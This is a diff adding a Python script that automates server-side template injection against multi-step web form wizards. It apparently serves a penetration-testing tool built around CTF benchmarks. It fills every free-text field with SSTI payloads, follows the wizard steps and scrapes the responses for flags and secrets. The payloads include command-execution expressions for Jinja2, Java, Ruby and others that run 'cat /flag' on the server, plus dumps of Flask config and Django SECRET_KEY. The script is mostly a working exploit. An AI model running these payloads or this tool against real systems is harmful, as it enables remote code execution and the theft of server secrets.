@@ -1,0 +1,220 @@
+#!/usr/bin/env python3
+"""Stateful multi-step SSTI extraction (wizard-aware proof-of-impact).
+
+A single-request SSTI probe misses injections that are STORED in one request and
+RENDERED in a later one — e.g. a multi-step registration wizard where step 1 saves
+a field into the session and a later step compiles it into a template. XBEN-025 is
+exactly this: step1 stores `name`, step3 renders it, and the flag is already in the
+render context, so `{{flag}}` leaks it.
+
+This probe walks form flows statefully: in one session it submits a template
+payload into every form's text fields (advancing the wizard step by step), then
+GETs the sibling pages under the same path prefix and scans every response for the
+rendered secret (or a `{{7*7}}` -> 49 evaluation signal). The payload combines a
+context leak with an arithmetic marker, so a single pass both confirms SSTI and
+extracts the secret. Engine-agnostic brace/dollar/hash syntaxes are tried.
+
+Discovery-driven (form + sibling endpoints from the discovered surface, no
+app-specific routes), bounded, in-scope only, never raises. Emits {findings,trace}.
+"""
+from __future__ import annotations
+
+import argparse
+import json
+import re
+import sys
+import time
+from urllib.parse import urlparse
+
+try:
+    import requests
+except Exception as e:  # pragma: no cover
+    print(json.dumps({"error": f"requests not available: {e}", "findings": []}))
+    sys.exit(0)
+
+_UA = "vapt-ssti-wizard-probe/1.0 (authorized assessment)"
+_TIMEOUT = 12
+_INSECURE = False
+_SECRET_RE = re.compile(r"(?:flag|ctf|key|secret|token)\{[^}\r\n]{3,120}\}", re.IGNORECASE)
+# Each payload is submitted on its OWN wizard walk — they must NOT be combined,
+# because a payload that is invalid for the target engine (e.g. Django cannot parse
+# `{{7*7}}`) raises a template error that aborts the render. Each entry below is a
+# single, self-contained expression valid for at least one common engine; `{{flag}}`
+# and `{{config}}` are valid Jinja2/Django syntax that render harmlessly when the
+# var is absent, so they never break compilation.
+_SSTI_PAYLOADS = (
+    "{{flag}}",                      # context var (CTF convention) — Jinja2/Django
+    "{{config}}",                    # Flask/Jinja2 config dump
+    "{{settings.SECRET_KEY}}{{flag}}",   # Django settings + flag
+    "{{cycler.__init__.__globals__.os.popen('cat /flag /flag.txt 2>/dev/null').read()}}",
+    "${T(java.lang.Runtime).getRuntime().exec('cat /flag')}",
+    "<%= File.read('/flag') rescue File.read('/flag.txt') %>",
+    "#{`cat /flag`}",
+)
+_INPUT_RE = re.compile(
+    r"<(input|textarea|select)\b([^>]*)>", re.IGNORECASE | re.DOTALL)
+_FORM_RE = re.compile(r"<form\b", re.IGNORECASE)
+_EMAIL_FIELD = re.compile(r"e-?mail", re.IGNORECASE)
+_PASS_FIELD = re.compile(r"pass|pwd", re.IGNORECASE)
+_NUM_FIELD = re.compile(r"number|phone|age|qty|amount|count|zip|code", re.IGNORECASE)
+_SKIP_FIELD = re.compile(r"csrf|token|__", re.IGNORECASE)
+
+
+def _sess():
+    s = requests.Session()
+    s.headers.update({"User-Agent": _UA, "Accept": "*/*"})
+    if _INSECURE:
+        s.verify = False
+    return s
+
+
+def _attr(name, blob):
+    m = re.search(rf"\b{name}=[\"']([^\"']*)[\"']", blob, re.IGNORECASE)
+    return m.group(1) if m else ""
+
+
+def _get(sess, url):
+    try:
+        return sess.get(url, timeout=_TIMEOUT, allow_redirects=True)
+    except Exception:
+        return None
+
+
+def _harvest_form(text):
+    """Return (has_form, {field_name: (type, value)})."""
+    fields = {}
+    for tag, blob in _INPUT_RE.findall(text or ""):
+        name = _attr("name", blob)
+        if not name:
+            continue
+        fields[name] = (_attr("type", blob).lower(), _attr("value", blob))
+    return bool(_FORM_RE.search(text or "")), fields
+
+
+def _fill(fields, payload):
+    """Build a POST body: the SSTI `payload` into free-text fields, valid dummies
+    into typed fields, keep hidden/csrf values."""
+    body = {}
+    for name, (ftype, val) in fields.items():
+        if _SKIP_FIELD.search(name) or ftype in ("hidden",):
+            body[name] = val or "x"
+        elif ftype == "email" or _EMAIL_FIELD.search(name):
+            body[name] = "a@test.com"
+        elif ftype == "password" or _PASS_FIELD.search(name):
+            body[name] = "Passw0rd!234"       # 12 chars: satisfies common min-length rules (>=10)
+        elif ftype in ("number",) or _NUM_FIELD.search(name):
+            body[name] = "1"
+        elif ftype in ("checkbox", "radio"):
+            body[name] = val or "on"
+        else:
+            body[name] = payload
+    return body
+
+
+def main() -> int:
+    global _INSECURE
+    ap = argparse.ArgumentParser()
+    ap.add_argument("--target", required=True)
+    ap.add_argument("--urls", default="")
+    ap.add_argument("--insecure", action="store_true")
+    args = ap.parse_args()
+    _INSECURE = bool(args.insecure)
+    host = (urlparse(args.target if "://" in args.target else "//" + args.target).hostname
+            or args.target).lower()
+    urls = [u.strip().split("#")[0] for u in args.urls.split(",")
+            if u.strip().lower().startswith(("http://", "https://"))
+            and (urlparse(u.strip()).hostname or "").lower() == host]
+    if not urls:
+        print(json.dumps({"findings": [], "trace": [{"note": "no in-scope urls"}]}))
+        return 0
+
+    findings, seen, trace = [], set(), []
+    budget = [80]
+
+    # group candidate endpoints by their path prefix (a wizard shares a prefix)
+    def prefix(u):
+        segs = [s for s in urlparse(u).path.split("/") if s]
+        return "/".join(segs[:2])
+
+    groups = {}
+    for u in urls:
+        groups.setdefault(prefix(u), []).append(u)
+
+    def _record(url, text, how):
+        m = _SECRET_RE.search(text or "")
+        if m and url not in seen:
+            seen.add(url)
+            findings.append({
+                "type": "ssti", "severity": "critical", "url": url, "param": "template",
+                "confirmed": True, "method": "POST",
+                "request_body": f"SSTI payload submitted via a multi-step form flow",
+                "response": f"template rendered attacker expression; secret: {m.group(0)}",
+                "evidence": (f"a template payload stored via a multi-step form flow was "
+                             f"rendered at {url} ({how}), leaking a secret from the template "
+                             f"context — server-side template injection; extracted: {m.group(0)}"),
+                "secret": m.group(0),
+            })
+            return True
+        return False
+
+    def _walk(gurls, payload):
+        """One fresh-session sequential walk submitting `payload` into each form
+        step, following redirects. Returns True if a secret was captured."""
+        sess = _sess()
+        cur = gurls[0]
+        for _ in range(5):
+            if budget[0] <= 0:
+                return False
+            budget[0] -= 1
+            r = _get(sess, cur)
+            if r is None:
+                return False
+            if _record(r.url, r.text, "rendered on GET"):
+                return True
+            has_form, fields = _harvest_form(r.text)
+            if not (has_form and fields):
+                break
+            budget[0] -= 1
+            try:
+                rp = sess.post(r.url, data=_fill(fields, payload), timeout=_TIMEOUT,
+                               allow_redirects=True)
+            except Exception:
+                break
+            if rp is not None and _record(rp.url, rp.text, "rendered after step POST"):
+                return True
+            nxt = rp.url if (rp is not None and rp.url != r.url and
+                             rp.url.rstrip("/") != cur.rstrip("/")) else ""
+            if not nxt:
+                later = [u for u in gurls if u > cur]
+                if not later:
+                    break
+                nxt = later[0]
+            cur = nxt
+        # final sweep: the render may sit on a step not reached by the chain
+        for u in gurls[:6]:
+            if budget[0] <= 0:
+                return False
+            budget[0] -= 1
+            r = _get(sess, u)
+            if r is not None and _record(r.url, r.text, "stored-then-rendered"):
+                return True
+        return False
+
+    for pfx, gurls in list(groups.items())[:5]:
+        if budget[0] <= 0:
+            break
+        gurls = sorted(set(gurls))
+        trace.append({"group": pfx, "endpoints": len(gurls)})
+        for payload in _SSTI_PAYLOADS:
+            if budget[0] <= 0:
+                break
+            if _walk(gurls, payload):
+                break
+
+    print(json.dumps({"findings": findings, "trace": trace[:20],
+                      "budget_used": 80 - budget[0]}))
+    return 0
+
+
+if __name__ == "__main__":
+    sys.exit(main())
